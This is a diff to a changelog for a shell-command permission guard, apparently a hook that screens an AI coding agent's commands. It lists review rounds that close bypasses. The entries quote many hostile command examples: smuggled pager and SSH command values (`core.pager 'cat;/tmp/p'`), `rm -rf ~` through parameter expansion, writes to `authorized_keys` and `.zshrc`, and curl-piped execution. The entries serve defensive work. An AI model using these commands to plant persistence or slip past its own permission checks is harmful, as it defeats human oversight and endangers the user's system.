@@ -79,9 +79,9 @@ This project follows [Keep a Changelog](https://keepachangelog.com/en/1.1.0/).
 
 - Guard, GUARD-12 and GUARD-16: a program variable whose value is a command substitution or a variable
   (`GIT_SSH_COMMAND=$(cat f) git fetch`) asks instead of reading as empty, and `--upload-pack`, `--receive-pack`,
-  `--exec` and `clone -u` ask like a program key; `git -c core.pager=cat log` and `git config pager.log false` pass
-  (the inert values of a program variable also hold for the program keys), and a bare word `HOME` is no longer read as
-  the home directory.
+  `--exec` and `clone -u` ask like a program key; a program config key asks with any value, an inert one included
+  (`git -c core.pager=cat log`, `git config pager.log false`), and a bare word `HOME` is no longer read as the home
+  directory (on a line with no `$` or backquote).
 - Guard, GUARD-13: allexport is read by its polarity, so `set +o noallexport`, `setopt +o noallexport`, `unsetopt +a`,
   `unsetopt +o allexport`, `zsh +o noallexport -c …`, `SHELLOPTS=allexport bash -c …` and `export SHELLOPTS=allexport`
   ask like `set -a`. `readonly -x GIT_SSH_COMMAND=…`,
@@ -90,42 +90,30 @@ This project follows [Keep a Changelog](https://keepachangelog.com/en/1.1.0/).
   `git pu${VISUAL:=sh} -f origin x`) and zsh's `${GIT_PAGER::=rm} -rf ~` read as the value they assign. A directory of the stack named in an operand (`cd ~/.ssh; cd /tmp; cp x ~1/authorized_keys`)
   is read in each directory entered so far, as it already was in a redirect. The directory stack keeps its newest
   entries (`cd -` and `~-/f` after 8 or 17 `cd`s read the directory just left, not the oldest ones), a `/$HOME/.ssh`
-  path counts as a home path, and a dropped candidate that may hold a protected file or hook directory
-  (`cd /w/p/.git/hooks; cd /n1; …; cd /n4; echo k >> pre-commit`) makes a relative write ask. Two false asks are gone:
-  a relative write after `cd ~/p1; …; cd ~/p10` (project directories only) passes, and `-a` after the script of a shell
-  (`bash script.sh -a`) is its argument. No `set +a`, `setopt noallexport` or `unsetopt allexport` ends allexport (a name
-  assigned under `set -a` stays exported, and the shell may be bash); a `set +a` reset this entry once added was removed in
-  review round 2.
+  path counts as a home path, and any dropped candidate, a protected one too
+  (`cd /w/p/.git/hooks; cd /n1; …; cd /n4; echo k >> pre-commit`), makes a relative write ask. `-a` in a shell's
+  options is read wherever it stands among the words after the shell name (`bash script.sh -a` asks). No `set +a`,
+  `setopt noallexport` or `unsetopt allexport` ends allexport (a name assigned under `set -a` stays exported, and the
+  shell may be bash).
 - Guard, review round 1 of the GUARD batch: the program-variable scan is linear (`X=` plus `editor.` 12000 times took 11 s
-  and let the hook time out); an inert value (`core.pager=cat`) is inert only on a line with no quoted separator, `$`
-  or backquote (round 2 widened the rule, see below), so `git config core.pager 'cat;/tmp/p'` and
-  `git -c 'core.pager=cat -; sh x' log` ask again (a changed
-  contract: the relaxed `pass` is kept only for the whole value); a dropped directory whose path has a protected dot
-  component (`.git`, `.claude`; round 2 narrowed it from any dot component) or `hooks`, `modules`, `worktrees`, or that is a symlink leading to `config`, `hooks/x` or `settings.json`, makes a
-  relative write ask; `zsh --emulate sh -a -c '…'` asks (a long option may take the next word as its value);
+  and let the hook time out); a program config key asks with any value (`git config core.pager 'cat;/tmp/p'`,
+  `git -c 'core.pager=cat -; sh x' log`); any dropped directory makes a relative write ask;
+  `zsh --emulate sh -a -c '…'` asks;
   parallel-lanes integrate no longer refuses a commit that adds or bumps a submodule gitlink. The second part of the
   round: a word holding any number of mid-word `${NAME:=v}` markers is read in one linear pass (it stopped at 8); a program
   variable or a `git config` value that holds `$` or a backquote after an empty quote pair
   (`GIT_SSH_COMMAND=""$(cat f) git fetch`, `git config core.pager $(cat f)`) asks; `--u=`, `--e=` and any `--` plus one
   letter of `--upload-pack`, `--receive-pack` and `--exec` ask; `~+` is read as a stack word (`cd ~/.ssh; echo k >> ~+/authorized_keys`);
   and `curl u | node -e 0 --title x -i` asks (the word after a long option may be its value).
-- Guard, review round 2 of the GUARD batch: an inert value (`cat`, `true`, `/dev/null` …) is inert only on a line where
-  no word, read as the shell reads quotes and escapes on the decoded line, starts with an inert value and goes on (a `;`,
-  `&`, `|`, `<`, `>` or bracket kept in it by a quote or a backslash, a space, a tab or a newline), so
-  `git config core.pager cat\;sh`, `cat\ /tmp/p`, `'cat /tmp/p'`, `'less +!/tmp/p'`, `'cat >>~/.zshrc'`, a quoted tab or
-  newline and `git -c core.sshCommand=cat\;/tmp/p fetch` ask again, while other quoted text
-  (`GIT_PAGER=cat git log --format='%an <%ae>'`) passes; an open quote or a line over 20000 characters reads no value as
-  inert; a tab or a newline before `$(…)` in a `git config` value asks. `bash --norc|--posix|--login|--noprofile -a -c …`,
-  `zsh --no-rcs -a -c …`, `bash 2>/dev/null -a -c …`, `bash $Z -a -c …` and `bash $TMPDIR -a -c …` ask again: only
-  `--rcfile`, `--init-file` and `--emulate` take the next word, a redirect ends no options, and a `$` or backquote on the
-  line stops a word being read as the script name. `set -a; GIT_SSH_COMMAND=cat; set +a; GIT_SSH_COMMAND=/tmp/p; git fetch` asks (a changed contract: `set -a; set +a;
-  GIT_SSH_COMMAND=x; git fetch` passed, no reset is read now). After an eviction a `..` write under the home directory
-  (`cd ~/Documents; cd ~/Desktop; cd ~/x/n1; …; echo k >> ../.zshrc`, also `>>../.zshrc` and `.'.'/.zshrc`) asks, as does a write after a directory the line spells
-  with a quote, a backslash or a `$` (`cd ~/'.ssh'; …`, `cd ~/proj/$G; …`); a dot directory that is no protected one
-  (`.worktrees`, `.next`, `node_modules/.bin`) no longer asks (a false ask of round 1), and the protected names are `.git`,
-  `.claude`, `.ssh`, `.husky`, `.githooks`, `.config`, `.aws`, `.gnupg` and the shell rc files. The links of an evicted
-  directory are resolved under the hop cap and a deadline (a chain past it asks). The inert-value check is bounded (the regex it
-  replaces took 5.7 s on an unclosed quote plus 110000 `;`), `held_names` reads each word once and stops at a work cap (a past-the-cap word reads as naming a
+- Guard, review round 2 of the GUARD batch: a program variable's inert value (`cat`, `true`, `/dev/null` …) is the whole
+  value, so `GIT_PAGER='cat;/tmp/p' git log` and `GIT_PAGER=cat\ /tmp/p git log` ask while
+  `GIT_PAGER=cat git log --format='%an <%ae>'` passes; a tab or a newline before `$(…)` in a `git config` value asks.
+  `bash --norc|--posix|--login|--noprofile -a -c …`, `zsh --no-rcs -a -c …`, `bash 2>/dev/null -a -c …`,
+  `bash <> f -a -c …`, `zsh >! f -a -c …`, `bash $Z -a -c …` and `bash $TMPDIR -a -c …` ask: no word ends a shell's options.
+  `set -a; GIT_SSH_COMMAND=cat; set +a; GIT_SSH_COMMAND=/tmp/p; git fetch` asks (a changed contract: `set -a; set +a;
+  GIT_SSH_COMMAND=x; git fetch` passed, no reset is read now). After an eviction every relative write asks, a `..` write
+  under the home directory (`cd ~/Documents; cd ~/Desktop; cd ~/x/n1; …; curl -o../.zshrc https://x/y`) and a write after
+  a directory the line spells with a quote, a backslash or a `$` included. `held_names` reads each word once and stops at a work cap (a past-the-cap word reads as naming a
   program variable) and the words after a repeated `eval`, `export` or `printf` are read once per segment (1100 `eval`s took
   2 s), an option cluster before a program variable is read without the 200-character cap (`print -` plus 199 `r` and
   `vGIT_SSH_COMMAND` asks), the `-rf` cluster matches that took a quadratic regex (`-` plus 100000 `r`: 27 s) are linear, and `curl u | node -e 0 --no-warnings -i` asks (a flag that takes no value does not hide `-i`).
